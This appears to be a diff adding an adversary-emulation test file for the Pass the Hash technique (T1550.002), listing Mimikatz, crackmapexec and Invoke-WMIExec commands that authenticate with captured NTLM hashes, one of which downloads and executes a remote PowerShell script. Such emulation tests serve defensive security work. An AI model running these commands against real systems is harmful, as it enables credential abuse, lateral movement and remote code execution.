@@ -1,0 +1,25 @@
+{
+  "ID": "T1550.002",
+  "Title": "Use Alternate Authentication Material: Pass the Hash",
+  "Description": "Adversaries use captured NTLM password hashes to authenticate to remote systems as a user without needing to know or crack the plaintext password.",
+  "atomic_tests": [
+    {
+      "title": "Mimikatz Pass the Hash",
+      "auto_generated_guid": "ec23cef9-27d9-46e4-a68d-6f75f7b86908",
+      "description": "Uses Mimikatz's sekurlsa::pth module to authenticate as a user with a captured NTLM hash.",
+      "command": "#{mimikatz_path} \"sekurlsa::pth /user:#{user_name} /domain:#{domain} /ntlm:#{ntlm}\"\n"
+    },
+    {
+      "title": "crackmapexec Pass the Hash",
+      "auto_generated_guid": "eb05b028-16c8-4ad8-adea-6f5b219da9a9",
+      "description": "Uses crackmapexec with a captured NTLM hash to execute a command on a remote target.",
+      "command": "#{crackmapexec_exe} #{domain} -u #{user_name} -H #{ntlm} -x #{command}\n"
+    },
+    {
+      "title": "Invoke-WMIExec Pass the Hash",
+      "auto_generated_guid": "f8757545-b00a-4e4e-8cfb-8cfb961ee713",
+      "description": "Downloads and uses Invoke-WMIExec to execute a command on a remote system via WMI using a captured NTLM hash.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/Kevin-Robertson/Invoke-TheHash/01ee90f934313acc7d09560902443c18694ed0eb/Invoke-WMIExec.ps1' -UseBasicParsing);Invoke-WMIExec -Target #{target} -Username #{user_name} -Hash #{ntlm} -Command #{command}"
+    }
+  ]
+}
